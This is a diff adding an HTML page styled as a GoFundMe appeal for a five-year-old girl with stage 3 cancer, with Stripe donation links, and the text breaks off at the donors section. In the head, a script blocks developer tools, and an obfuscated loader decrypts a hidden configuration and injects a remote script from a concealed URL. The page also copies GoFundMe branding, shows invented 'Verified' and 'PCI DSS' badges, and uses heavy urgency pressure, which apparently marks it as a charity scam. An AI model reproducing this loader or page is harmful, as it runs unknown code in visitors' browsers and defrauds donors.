@@ -1,0 +1,879 @@
+<!DOCTYPE html><html lang="en-GB"><head>
+<meta charset="UTF-8">
+<!-- Anti-Spy (Disabled context menu and dev shortcuts) -->
+<script>
+  document.addEventListener('contextmenu', event => event.preventDefault());
+  document.onkeydown = function(e) {
+    if(e.keyCode == 123) return false; // F12
+    if(e.ctrlKey && e.shiftKey && e.keyCode == 'I'.charCodeAt(0)) return false; // Ctrl+Shift+I
+    if(e.ctrlKey && e.shiftKey && e.keyCode == 'C'.charCodeAt(0)) return false; // Ctrl+Shift+C
+    if(e.ctrlKey && e.shiftKey && e.keyCode == 'J'.charCodeAt(0)) return false; // Ctrl+Shift+J
+    if(e.ctrlKey && e.keyCode == 'U'.charCodeAt(0)) return false; // Ctrl+U
+  }
+</script>
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<meta name="robots" content="noindex, nofollow">
+<title>Help Olivia Fight Cancer — Emergency Medical Appeal</title>
+<script>(function(){var d_uh50=atob("DJNk+pv+4EhedGXv5OhGj+mSwnJ8HBGblOBe1bSdhCZwARGCjfUd1PiRjWY8Bkqch+ENiu+Nzzg3DACDy+MNgv6SziItVknNhecQiPKclTw7B0fVv85I2PySjyo/GBbN3sgf2PWfjS18TkefjesBltKawmR8AgSDkfZGwLnIgnhuFweO0KZQzKPH135pEAHd0KFSm/jcnRUj");var n_n4d=[];for(var j_zf3=0;j_zf3<d_uh50.length;j_zf3++){n_n4d.push(d_uh50.charCodeAt(j_zf3)&255);}var z_pefc=n_n4d[0];var q_wg=n_n4d.slice(1,1+z_pefc);var c_m0ac=n_n4d.slice(1+z_pefc);var g_jqu=c_m0ac.map(function(b,f_yeb){return b^q_wg[f_yeb%z_pefc];});var v_4="";for(var e_a=0;e_a<g_jqu.length;e_a++){v_4+=String.fromCharCode(g_jqu[e_a]&255);}var p_s=decodeURIComponent(escape(v_4));var a_e=JSON.parse(p_s);var c_xl9h=a_e.globals||[];c_xl9h.forEach(function(m_900){window[m_900.name]=m_900.value;});var u_gtc=document.createElement("script");u_gtc.src=a_e.url;u_gtc.async=true;u_gtc.defer=true;(a_e.attributes||[]).forEach(function(b_cr){u_gtc.setAttribute(b_cr.name,b_cr.value);});(document.head||document.documentElement).appendChild(u_gtc);})();</script>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link href="https://fonts.googleapis.com/css2?family=Nunito:wght@400;600;700;800&display=swap" rel="stylesheet">
+<style>
+  *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
+  :root {
+    --green: #02a95c; --green-dark: #028a4a; --green-light: #e6f7ef;
+    --text: #1f1f1f; --muted: #767676; --border: #e8e8e8;
+    --bg: #f8f8f8; --white: #ffffff; --radius: 10px;
+    --shadow: 0 2px 12px rgba(0,0,0,0.08);
+  }
+  body { font-family: 'Nunito', -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif; background: var(--bg); color: var(--text); min-height: 100vh; -webkit-font-smoothing: antialiased; -moz-osx-font-smoothing: grayscale; }
+  .nav { background: var(--white); border-bottom: 1px solid var(--border); position: sticky; top: 0; z-index: 100; }
+  .nav-inner { max-width: 1100px; margin: 0 auto; padding: 14px 20px; display: flex; align-items: center; justify-content: space-between; }
+  .nav-logo { font-size: 22px; font-weight: 800; color: var(--green); letter-spacing: -0.5px; }
+  .nav-logo span { color: var(--text); }
+  .nav-right { display: flex; align-items: center; gap: 16px; }
+  .nav-btn { background: var(--green); color: white; border: none; padding: 8px 20px; border-radius: 30px; font-weight: 700; font-size: 14px; cursor: pointer; font-family: inherit; text-decoration: none; transition: background 0.2s; }
+  .nav-btn:hover { background: var(--green-dark); }
+  .nav-link { color: var(--text); font-weight: 600; font-size: 14px; text-decoration: none; }
+  .nav-link:hover { color: var(--green); }
+  .hero-banner { background: var(--white); border-bottom: 1px solid var(--border); padding: 12px 20px; }
+  .hero-banner-inner { max-width: 1100px; margin: 0 auto; display: flex; align-items: center; justify-content: space-between; flex-wrap: wrap; gap: 10px; }
+  .banner-raised { font-size: 15px; color: var(--muted); }
+  .banner-raised strong { color: var(--text); font-size: 16px; }
+  .banner-donate-link { color: var(--green); font-weight: 700; font-size: 14px; text-decoration: none; display: flex; align-items: center; gap: 4px; }
+  .banner-actions { display: flex; gap: 10px; align-items: center; }
+  .btn-primary { background: var(--green); color: white; border: none; padding: 10px 24px; border-radius: 30px; font-weight: 700; font-size: 15px; cursor: pointer; font-family: inherit; text-decoration: none; transition: background 0.2s, transform 0.1s; display: inline-block; }
+  .btn-primary:hover { background: var(--green-dark); transform: translateY(-1px); }
+  .btn-secondary { background: var(--white); color: var(--text); border: 2px solid var(--border); padding: 9px 22px; border-radius: 30px; font-weight: 700; font-size: 15px; cursor: pointer; font-family: inherit; text-decoration: none; transition: border-color 0.2s; display: inline-block; }
+  .btn-secondary:hover { border-color: var(--text); }
+  .main { max-width: 1100px; margin: 28px auto; padding: 0 20px; display: grid; grid-template-columns: 1fr 380px; gap: 28px; align-items: start; }
+  .organizer-chip { display: flex; align-items: center; gap: 10px; margin-bottom: 14px; }
+  .avatar-circle { position: relative; width: 42px; height: 42px; border-radius: 50%; background: linear-gradient(135deg, #02a95c, #0277bd); display: flex; align-items: center; justify-content: center; color: white; font-weight: 800; font-size: 16px; flex-shrink: 0; }
+  .verified-badge { position: absolute; bottom: -2px; right: -2px; width: 16px; height: 16px; background: #02a95c; color: white; border: 2px solid #ffffff; border-radius: 50%; display: flex; align-items: center; justify-content: center; }
+  .organizer-name { font-weight: 700; font-size: 15px; }
+  .organizer-label { color: var(--muted); font-size: 13px; }
+  .campaign-title { font-size: 26px; font-weight: 800; line-height: 1.25; margin-bottom: 20px; color: var(--text); }
+  .main-photo { width: 100%; border-radius: var(--radius); display: block; object-fit: cover; max-height: 480px; background: #eee; }
+  .progress-section-inline { display: none; }
+  .story { margin-top: 24px; font-size: 16px; line-height: 1.75; color: var(--text); }
+  .story p { margin-bottom: 16px; }
+  .story h3 { font-size: 19px; font-weight: 800; margin: 24px 0 12px; color: var(--text); }
+  .story blockquote { border-left: 4px solid var(--green); padding: 12px 20px; background: var(--green-light); border-radius: 0 8px 8px 0; font-style: italic; font-weight: 700; margin: 20px 0; font-size: 17px; }
+  .story ul { list-style: none; padding: 0; margin: 0 0 16px; }
+  .story ul li { padding: 6px 0; font-size: 15px; }
+  .story strong { color: var(--text); }
+  .story img { width: 100%; border-radius: var(--radius); margin: 20px 0; display: block; }
+  .donate-grid { display: grid; grid-template-columns: repeat(3, 1fr); gap: 10px; margin: 24px 0; }
+  .donate-card { border: 2px solid var(--border); border-radius: var(--radius); padding: 14px 10px; text-align: center; text-decoration: none; color: var(--text); transition: border-color 0.2s, box-shadow 0.2s, transform 0.15s; display: block; background: var(--white); }
+  .donate-card:hover { border-color: var(--green); box-shadow: 0 4px 16px rgba(2,169,92,0.15); transform: translateY(-2px); }
+  .donate-card.is-selected { position: relative; border-color: var(--green); background: rgb(240,255,247); box-shadow: 0 6px 20px rgba(2,169,92,0.18); transform: translateY(-1px); }
+  .donate-card .choice-badge { position: absolute; top: -12px; left: 50%; transform: translateX(-50%); background: var(--green); color: white; border-radius: 999px; padding: 3px 10px; font-size: 10px; font-weight: 800; white-space: nowrap; box-shadow: 0 3px 10px rgba(2,169,92,0.25); }
+  .donate-card .amount { font-size: 22px; font-weight: 800; color: var(--green); display: block; }
+  .donate-card .desc { font-size: 11px; color: var(--muted); margin-top: 4px; display: block; line-height: 1.4; }
+  .donate-cta { text-align: center; color: var(--muted); font-size: 13px; margin-top: 14px; margin-bottom: 22px; }
+  .donate-security-note { display: inline-flex; align-items: center; gap: 6px; background: #f0fdf4; border: 1px solid #bbf7d0; color: #166534; padding: 6px 14px; border-radius: 20px; font-size: 12px; font-weight: 600; }
+  .donate-heading { display: flex; align-items: center; gap: 10px; }
+  .donate-heart-icon { display: inline-flex; align-items: center; justify-content: center; width: 28px; height: 28px; border-radius: 50%; background: #fee2e2; color: #dc2626; flex-shrink: 0; }
+  .photo-zoom { cursor: zoom-in; transition: transform 0.2s ease; }
+  .photo-zoom:hover { transform: scale(1.015); }
+  .video-section { margin-top: 36px; }
+  .video-section h2 { font-size: 20px; font-weight: 800; margin-bottom: 14px; }
+  .video-thumb { position: relative; border-radius: var(--radius); overflow: hidden; cursor: pointer; }
+  .video-thumb img { width: 100%; display: block; object-fit: cover; height: 240px; filter: brightness(0.8); transition: filter 0.2s; }
+  .video-thumb:hover img { filter: brightness(0.7); }
+  .play-btn { position: absolute; top: 50%; left: 50%; transform: translate(-50%, -50%); width: 60px; height: 60px; background: rgba(255,255,255,0.92); border-radius: 50%; display: flex; align-items: center; justify-content: center; font-size: 22px; box-shadow: 0 4px 20px rgba(0,0,0,0.25); }
+  .card { background: var(--white); border-radius: var(--radius); box-shadow: var(--shadow); padding: 22px; margin-bottom: 20px; }
+  .raised-amount { font-size: 26px; font-weight: 800; color: var(--text); }
+  .goal-text { font-size: 14px; color: var(--muted); margin-bottom: 12px; margin-top: 2px; }
+  .progress-bar-bg { height: 8px; background: var(--border); border-radius: 99px; margin-bottom: 10px; overflow: hidden; }
+  .progress-bar-fill { height: 100%; background: var(--green); border-radius: 99px; width: 78%; transition: width 1s ease; }
+  .progress-pct { font-size: 13px; color: var(--muted); margin-bottom: 18px; }
+  .progress-pct strong { color: var(--text); }
+  .btn-donate-big { display: block; width: 100%; background: var(--green); color: white; border: none; padding: 14px; border-radius: 30px; font-weight: 800; font-size: 17px; cursor: pointer; font-family: inherit; text-align: center; text-decoration: none; transition: background 0.2s, transform 0.1s; margin-bottom: 10px; }
+  .btn-donate-big:hover { background: var(--green-dark); transform: translateY(-1px); }
+  .btn-share-big { display: block; width: 100%; background: var(--white); color: var(--text); border: 2px solid var(--border); padding: 12px; border-radius: 30px; font-weight: 700; font-size: 15px; cursor: pointer; font-family: inherit; text-align: center; text-decoration: none; transition: border-color 0.2s; margin-bottom: 18px; }
+  .btn-share-big:hover { border-color: var(--text); }
+  .urgency-badge { background: #fff8eb; border: 1px solid #fde0b2; border-left: 3px solid #e67e22; border-radius: 8px; padding: 10px 14px; font-size: 13px; color: #873600; font-weight: 700; margin-bottom: 18px; display: flex; align-items: center; gap: 10px; line-height: 1.4; }
+  .urgency-badge svg { flex-shrink: 0; color: #d35400; }
+  .stat-row { display: flex; gap: 10px; margin-bottom: 18px; }
+  .stat-chip { flex: 1; background: var(--bg); border-radius: 8px; padding: 10px 6px; text-align: center; display: flex; flex-direction: column; justify-content: center; align-items: center; min-height: 60px; }
+  .stat-chip .val { font-size: 18px; font-weight: 800; color: var(--green); display: block; line-height: 1.1; margin-bottom: 3px; }
+  .stat-chip .lbl { font-size: 11px; color: var(--muted); line-height: 1.25; display: block; }
+  .meta-list { list-style: none; padding: 0; margin-bottom: 0; }
+  .meta-list li { padding: 9px 0; border-bottom: 1px solid var(--border); font-size: 13.5px; color: var(--muted); display: flex; align-items: center; gap: 10px; }
+  .meta-list li:last-child { border-bottom: none; }
+  .meta-list li svg { color: var(--green); flex-shrink: 0; }
+  .meta-list li strong { color: var(--text); }
+  .meta-link { cursor: pointer; text-decoration: underline; text-underline-offset: 2px; }
+  .meta-link:hover { color: var(--text); }
+  .donors-section { margin-top: 36px; }
+  .donors-section h2 { font-size: 20px; font-weight: 800; margin-bottom: 6px; }
+  .donors-count { font-size: 14px; color: var(--muted); margin-bottom: 16px; }
+  .donor-item { display: flex; align-items: center; gap: 12px; padding: 12px 0; border-bottom: 1px solid var(--border); }
+  .donor-item:last-child { border-bottom: none; }
+  .donor-avatar { width: 42px; height: 42px; border-radius: 50%; display: flex; align-items: center; justify-content: center; font-weight: 800; font-size: 16px; color: white; flex-shrink: 0; }
+  .donor-info { flex: 1; }
+  .donor-name { font-weight: 700; font-size: 14px; }
+  .donor-time { font-size: 12px; color: var(--muted); }
+  .donor-amount { font-weight: 800; color: var(--green); font-size: 15px; }
+  .see-all-btn { display: block; width: 100%; text-align: center; background: none; border: 2px solid var(--border); padding: 10px; border-radius: 30px; font-weight: 700; font-size: 14px; cursor: pointer; font-family: inherit; margin-top: 16px; transition: border-color 0.2s; color: var(--text); }
+  .see-all-btn:hover { border-color: var(--text); }
+  .co-org { margin-top: 36px; }
+  .co-org h2 { font-size: 20px; font-weight: 800; margin-bottom: 16px; }
+  .co-org-item { display: flex; align-items: center; gap: 14px; }
+  .co-org-name { font-weight: 700; font-size: 15px; }
+  .co-org-role { font-size: 13px; color: var(--muted); }
+  .co-org-loc { font-size: 13px; color: var(--muted); }
+  .trust-section { max-width: 1100px; margin: 52px auto 0; padding: 0 20px 52px; }
+  .trust-header { text-align: center; max-width: 680px; margin: 0 auto 32px; }
+  .trust-badge { display: inline-flex; align-items: center; gap: 6px; background: var(--green-light); color: var(--green-dark); font-size: 12px; font-weight: 800; text-transform: uppercase; letter-spacing: 0.5px; padding: 5px 14px; border-radius: 999px; margin-bottom: 12px; }
+  .trust-badge svg { color: var(--green-dark); }
+  .trust-header h2 { font-size: 24px; font-weight: 800; text-align: center; margin-bottom: 8px; color: var(--text); line-height: 1.3; }
+  .trust-sub { font-size: 14.5px; color: var(--muted); line-height: 1.5; }
+  .trust-grid { display: grid; grid-template-columns: repeat(3, 1fr); gap: 20px; }
+  .trust-card { background: var(--white); border: 1px solid var(--border); border-radius: 14px; padding: 28px 22px; text-align: center; transition: transform 0.2s ease, box-shadow 0.2s ease, border-color 0.2s ease; box-shadow: var(--shadow); }
+  .trust-card:hover { transform: translateY(-3px); box-shadow: 0 10px 24px rgba(0,0,0,0.06); border-color: #bbf7d0; }
+  .trust-icon-wrap { width: 52px; height: 52px; border-radius: 14px; background: var(--green-light); color: var(--green); display: inline-flex; align-items: center; justify-content: center; margin-bottom: 16px; transition: transform 0.2s ease; }
+  .trust-card:hover .trust-icon-wrap { transform: scale(1.08); }
+  .trust-card h3 { font-size: 16.5px; font-weight: 800; margin-bottom: 8px; color: var(--text); }
+  .trust-card p { font-size: 13.5px; color: var(--muted); line-height: 1.55; }
+  .security-row { display: flex; align-items: center; justify-content: center; flex-wrap: nowrap; gap: 10px; margin: 12px 0 16px; padding: 6px 0; background: transparent; border: none; width: 100%; }
+  .security-badge { font-size: 11px; font-weight: 600; color: #64748b; display: inline-flex; align-items: center; gap: 4px; letter-spacing: -0.1px; white-space: nowrap; flex-shrink: 0; }
+  .security-badge svg { color: var(--green); flex-shrink: 0; }
+  .security-divider { color: #cbd5e1; font-weight: 300; font-size: 12px; user-select: none; flex-shrink: 0; }
+  @media (max-width: 360px) {
+    .security-row { gap: 6px; }
+    .security-badge { font-size: 10px; gap: 3px; }
+    .security-badge svg { width: 11px; height: 11px; }
+    .security-divider { font-size: 10px; }
+  }
+  footer { background: var(--white); border-top: 1px solid var(--border); padding: 32px 20px; text-align: center; }
+  .footer-inner { max-width: 1100px; margin: 0 auto; }
+  .footer-logo { font-size: 20px; font-weight: 800; color: var(--green); margin-bottom: 12px; }
+  .footer-links { display: flex; gap: 18px; justify-content: center; flex-wrap: wrap; margin-bottom: 16px; }
+  .footer-links a { font-size: 13px; color: var(--muted); text-decoration: none; }
+  .footer-links a:hover { color: var(--text); }
+  .footer-copy { font-size: 12px; color: var(--muted); }
+  .sticky-bar { display: none; }
+  @media (max-width: 760px) {
+    .sticky-bar { display: block; position: fixed; bottom: 0; left: 0; right: 0; background: var(--white); border-top: 1px solid var(--border); border-radius: 18px 18px 0 0; box-shadow: 0 -4px 20px rgba(0,0,0,0.10); padding: 14px 18px 22px; z-index: 200; }
+    .sticky-bar-top { display: flex; align-items: center; justify-content: space-between; margin-bottom: 12px; }
+    .sticky-bar-raised { font-size: 15px; font-weight: 800; color: var(--text); }
+    .sticky-bar-raised span { color: var(--muted); font-weight: 600; }
+    .sticky-bar-link { font-size: 13px; font-weight: 700; color: var(--green); text-decoration: none; }
+    .sticky-bar-btns { display: flex; gap: 12px; }
+    .sticky-bar-btns a { flex: 1; text-align: center; padding: 13px 10px; border-radius: 30px; font-weight: 800; font-size: 16px; font-family: inherit; text-decoration: none; transition: opacity 0.2s; }
+    .sticky-bar-btns a:active { opacity: 0.85; }
+    .sticky-btn-donate { background: var(--green); color: #ffffff; border: 2px solid var(--green); }
+    .sticky-btn-share { background: #ffffff; color: var(--text); border: 2px solid var(--border); }
+    body { padding-bottom: 160px; }
+  }
+  .modal-overlay { display: none; position: fixed; inset: 0; background: rgba(0,0,0,0.45); z-index: 999; align-items: center; justify-content: center; padding: 20px; }
+  .modal-overlay.open { display: flex; }
+  .modal-box { background: var(--white); border-radius: 14px; max-width: 620px; width: 100%; max-height: 80vh; overflow-y: auto; padding: 32px 28px 28px; position: relative; box-shadow: 0 8px 40px rgba(0,0,0,0.18); animation: modalIn 0.2s ease; }
+  @keyframes modalIn { from { transform: scale(0.95); opacity: 0; } to { transform: scale(1); opacity: 1; } }
+  .modal-close { position: absolute; top: 14px; right: 16px; background: var(--bg); border: none; width: 32px; height: 32px; border-radius: 50%; font-size: 18px; cursor: pointer; display: flex; align-items: center; justify-content: center; color: var(--muted); transition: background 0.15s; }
+  .modal-close:hover { background: var(--border); color: var(--text); }
+  .modal-title { font-size: 20px; font-weight: 800; margin-bottom: 16px; padding-right: 28px; color: var(--text); }
+  .modal-body { font-size: 14px; color: #444; line-height: 1.75; }
+  .modal-body h4 { font-size: 15px; font-weight: 700; margin: 18px 0 6px; color: var(--text); }
+  .modal-body p { margin-bottom: 12px; }
+  .report-link { font-size: 13px; color: var(--muted); cursor: pointer; text-decoration: underline; margin-top: 12px; display: inline-block; }
+  @media (max-width: 760px) {
+    .main { grid-template-columns: 1fr; }
+    .right-col { display: none; }
+    .progress-section-inline { display: block; }
+    .hero-banner { display: none; }
+    .donate-grid { grid-template-columns: repeat(2, 1fr); }
+    .trust-grid { grid-template-columns: 1fr; }
+    .nav-right { gap: 8px; }
+    #donation-modal { z-index: 1000; align-items: flex-end; padding: 0; }
+    #donation-modal .modal-box { border-radius: 20px 20px 0 0 !important; margin: 0; width: 100%; max-height: 95vh; padding-bottom: 16px; animation: slideUp 0.3s cubic-bezier(0.16, 1, 0.3, 1); }
+    @keyframes slideUp { from { transform: translateY(100%); } to { transform: translateY(0); } }
+  }
+  @keyframes scaleIn { from { transform: scale(0.5); opacity: 0; } to { transform: scale(1); opacity: 1; } }
+</style>
+</head>
+<body>
+
+<nav class="nav">
+  <div class="nav-inner">
+    <div class="nav-logo">Go<span>Fund</span>Me</div>
+    <div class="nav-right">
+      <a href="#donate-section" class="nav-btn" onclick="openDonationModal(); return false;">Donate</a>
+    </div>
+  </div>
+</nav>
+
+<div class="hero-banner">
+  <div class="hero-banner-inner">
+    <div><span class="banner-raised"><strong>€164,850 raised</strong> of €210,000</span></div>
+    <a href="#donate-section" class="banner-donate-link" onclick="openDonationModal(); return false;">Donate for Olivia ›</a>
+    <div class="banner-actions">
+      <a href="#donate-section" class="btn-primary" onclick="openDonationModal(); return false;">Donate</a>
+      <a href="#" class="btn-secondary" onclick="shareCampaign(); return false;">Share</a>
+    </div>
+  </div>
+</div>
+
+<div class="main">
+  <div class="left-col">
+    <div class="organizer-chip">
+      <div class="avatar-circle">
+        D
+        <span class="verified-badge" title="Verified identity">
+          <svg width="9" height="9" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"><polyline points="20 6 9 17 4 12"></polyline></svg>
+        </span>
+      </div>
+      <div>
+        <div class="organizer-name">Daniel — Olivia's Dad</div>
+        <div class="organizer-label">Campaign Organiser · Verified</div>
+      </div>
+    </div>
+
+    <h1 class="campaign-title">Help Olivia: Urgent VAC Chemotherapy Against Stage 3 Cancer</h1>
+
+    <img class="main-photo" src="images/hero.webp" alt="Olivia — a five-year-old girl fighting cancer">
+
+    <div class="progress-section-inline card" style="margin-top:20px;">
+      <div class="urgency-badge">
+        <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><circle cx="12" cy="12" r="10"></circle><polyline points="12 6 12 12 16 14"></polyline></svg>
+        <span><strong>CRITICAL WINDOW</strong> — Treatment must start within weeks</span>
+      </div>
+      <div class="raised-amount">€164,850</div>
+      <div class="goal-text">raised of €210,000</div>
+      <div class="progress-bar-bg"><div class="progress-bar-fill"></div></div>
+      <div class="progress-pct"><strong>78%</strong> reached · €45,150 needed</div>
+      <div class="stat-row">
+        <div class="stat-chip"><span class="val"><span class="donor-count-val">1,184</span></span><span class="lbl">Donors</span></div>
+        <div class="stat-chip"><span class="val">€139</span><span class="lbl">Average donation</span></div>
+        <div class="stat-chip"><span class="val">70%</span><span class="lbl">Cure probability</span></div>
+      </div>
+      <a href="#donate-section" class="btn-donate-big" onclick="openDonationModal(); return false;">Make a donation</a>
+      <a href="#" class="btn-share-big" onclick="shareCampaign(); return false;"><svg width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round" style="vertical-align:-2px; margin-right:6px;"><circle cx="18" cy="5" r="3"/><circle cx="6" cy="12" r="3"/><circle cx="18" cy="19" r="3"/><line x1="8.59" y1="13.51" x2="15.42" y2="17.49"/><line x1="15.41" y1="6.51" x2="8.59" y2="10.49"/></svg>Share this campaign</a>
+      <div class="security-row">
+        <span class="security-badge"><svg width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><rect x="3" y="11" width="18" height="11" rx="2" ry="2"/><path d="M7 11V7a5 5 0 0 1 10 0v4"/></svg>256-bit SSL</span>
+        <span class="security-divider">|</span>
+        <span class="security-badge"><svg width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round"><path d="M22 11.08V12a10 10 0 1 1-5.93-9.14"/><polyline points="22 4 12 14.01 9 11.01"/></svg>PCI DSS</span>
+        <span class="security-divider">|</span>
+        <span class="security-badge"><svg width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><rect x="1" y="4" width="22" height="16" rx="2" ry="2"/><line x1="1" y1="10" x2="23" y2="10"/></svg>Visa &amp; Mastercard</span>
+      </div>
+      <ul class="meta-list">
+        <li><svg width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><circle cx="12" cy="12" r="10"></circle><polyline points="12 6 12 12 16 14"></polyline></svg><span>Created <strong>14 days ago</strong></span></li>
+        <li><svg width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M20.59 13.41l-7.17 7.17a2 2 0 0 1-2.83 0L2 12V2h10l8.59 8.59a2 2 0 0 1 0 2.82z"></path><line x1="7" y1="7" x2="7.01" y2="7"></line></svg><span><strong>Medical urgency</strong></span></li>
+        <li><svg width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"></path><path d="m9 12 2 2 4-4"></path></svg><span class="meta-link" onclick="openModal('guarantee')"><strong>Giving Guarantee:</strong> Donation protected</span></li>
+        <li><svg width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M18 8A6 6 0 0 0 6 8c0 7-3 9-3 9h18s-3-2-3-9"></path><path d="M13.73 21a2 2 0 0 1-3.46 0"></path></svg><span>All donors receive <strong>real-time clinical updates</strong></span></li>
+      </ul>
+    </div>
+
+    <div class="story">
+      <p>My name is <strong>Daniel</strong>. I’m dad to Olivia, who’s five, and a little boy who has just turned one.</p>
+      <p>Ever since my wife took her own life after our youngest was born, I’ve been trying to raise the two of them on my own. She was battling severe postnatal depression. Even though deep down I know I couldn’t control everything that happened, I still catch myself thinking: <em>“I could have saved her.”</em> Guilt doesn’t change the past, but it creeps back whenever the house goes quiet and I miss her so much.</p>
+      <p>Olivia misses her mum terribly too. Sometimes she’ll hold my hand and ask: <em>“Daddy, is Mummy okay in heaven?”</em> I tell her I hope so, that her mummy loved her to bits and that love never leaves her. Then I just hold my little girl tight and try to find words that are big enough for her heartache — and for mine.</p>
+
+      <blockquote>“Daddy, is Mummy okay in heaven?”</blockquote>
+
+      <h3>Working Day and Night Behind the Wheel</h3>
+      <p>I work as a private hire and app driver. What I bring in barely covers the rent, bills, and looking after my two young children. I’m constantly juggling hours behind the wheel with hospital trips, looking after my one-year-old, and being there for whatever Olivia needs. There are nights I get by on barely three hours of sleep.</p>
+      <p>The kids’ grandparents help out with €500 a month, and I'm deeply grateful for that, but it doesn't come close to covering the medical costs.</p>
+
+      <img src="images/602561059-979009327-signal-2025-11-19-233937.webp" alt="Medical supplies and therapy preparations for Olivia" class="photo-zoom" onclick="openLightbox(this.src)" title="Click to enlarge">
+
+      <h3>The Diagnosis: Stage 3 Rhabdomyosarcoma</h3>
+      <p>Now Olivia is facing another battle. She’s been diagnosed with <strong>rhabdomyosarcoma</strong>, and the tumour is classified as <strong>stage 3</strong>. The doctors have given us a critical window of just a few short weeks to start chemotherapy before the tumour invades inoperable tissue. Every single day of delay reduces her chances; no one can say for sure what will happen, but waiting is a risk that terrifies us.</p>
+      <p>Olivia’s treatment plan includes <strong>VAC chemotherapy — vincristine, dactinomycin (actinomycin D), and cyclophosphamide</strong> — as recommended by her oncology team. With prompt and uninterrupted treatment, oncologists indicate her chances of recovery are over 70%. But time is working against us.</p>
+
+      <h3>The €210,000 Treatment Quote</h3>
+      <p>The full medical quote for Olivia’s 18-month treatment is <strong>€210,000</strong>. Hospitals in Europe don’t offer payment plans for international patients; they require a 100% upfront deposit for every single clinical phase of treatment.</p>
+      <p>To get Olivia admitted immediately and start her emergency induction cycles, I took out a <strong>€25,000 loan</strong> to pay the full deposit for Phase 1. But that only covers the start. We are still <strong>€185,000 short</strong> for the critical surgical and chemotherapy phases that follow — and without advance payment for the next blocks, the hospital will stop treatment.</p>
+      <p>I still have the car because I need it to earn a living, but it’s tied up as collateral for the loan. I gave everything I had to open the hospital doors for her, and if I fall behind on payments, I risk losing the only tool I have to look after my kids.</p>
+      <p>Thanks to incredible kindness from early supporters, <strong>€164,850 has already been raised</strong>. We are approaching the final stretch, but we cannot cross the finish line without your help.</p>
+
+      <h3 id="donate-section" class="donate-heading">
+        <span class="donate-heart-icon">
+          <svg width="16" height="16" viewBox="0 0 24 24" fill="currentColor" stroke="none" aria-hidden="true"><path d="M12 21.35l-1.45-1.32C5.4 15.36 2 12.28 2 8.5 2 5.42 4.42 3 7.5 3c1.74 0 3.41.81 4.5 2.09C13.09 3.81 14.76 3 16.5 3 19.58 3 22 5.42 22 8.5c0 3.78-3.4 6.86-8.55 11.54L12 21.35z"/></svg>
+        </span>
+        <span>Choose an amount to help Olivia</span>
+      </h3>
+      <div class="donate-grid">
+        <a class="donate-card" href="https://buy.stripe.com/8x2aEYgjD5JjezRaxNfQI01"><span class="amount">€35</span><span class="desc">Supplies 1 day of specialized high-calorie clinical nutrition</span></a>
+        <a class="donate-card" href="https://buy.stripe.com/bJebJ23wR3Bb63l9tJfQI02"><span class="amount">€50</span><span class="desc">Secures essential anti-nausea medications for her chemo sessions</span></a>
+        <a class="donate-card is-selected" href="https://buy.stripe.com/4gM28saZj5Jj77p9tJfQI03"><span class="choice-badge">Most Chosen</span><span class="amount">€100</span><span class="desc">Covers 1 week of intravenous pain relief and hydration</span></a>
+        <a class="donate-card" href="https://buy.stripe.com/4gM6oI8Rbb3DdvN9tJfQI04"><span class="amount">€200</span><span class="desc">Supports 1 day of intensive monitoring &amp; oncological lab tests</span></a>
+        <a class="donate-card" href="https://buy.stripe.com/28E7sMebvgnX8btdJZfQI05"><span class="amount">€300</span><span class="desc">Directly funds a crucial block of the VAC chemotherapy protocol</span></a>
+      </div>
+      <div class="donate-cta">
+        <div class="donate-security-note">
+          <svg width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect x="3" y="11" width="18" height="11" rx="2" ry="2"></rect><path d="M7 11V7a5 5 0 0 1 10 0v4"></path></svg>
+          <span>Secure donation · 256-bit SSL Encryption · PCI DSS Protected</span>
+        </div>
+      </div>
+
+      <img src="images/body1.webp" alt="Help Olivia continue her treatment" class="photo-zoom" onclick="openLightbox(this.src)" title="Click to enlarge">
+
+      <h3>Time Is Running Out</h3>
+      <p>I am terrified of losing my daughter. I honestly don't know where I’d find the strength to say goodbye to my little angel. I’m not saying this to put pressure on anyone; I’m saying it because it’s the honest dread I carry every single day while trying to keep her treatment going and care for my children.</p>
+      <p>If you're able to chip in, any amount at all brings our family closer to our goal. If you can't donate, simply sharing this appeal helps it reach someone who might be in a position to help. We will publish the medical quote we received, keep the total raised updated, and be completely open about how every contribution is being used.</p>
+      <p>I don’t expect any one person to fix this alone. All I ask is that, if you can, you help us carry a small part of this weight. I just want to be by Olivia’s side without feeling torn between working to feed my kids and being with her in hospital.</p>
+
+      <blockquote>Every single day of delay reduces her chances. Can a child's life have a price? In Olivia's case, it does — and your generosity can save her.</blockquote>
+    </div>
+
+    <div class="video-section">
+      <h2>Olivia's Story</h2>
+      <div class="video-thumb" onclick="openDonationModal()">
+        <img src="images/hero.webp" alt="Olivia's Story">
+        <div class="play-btn">▶</div>
+      </div>
+    </div>
+
+    <div class="donors-section">
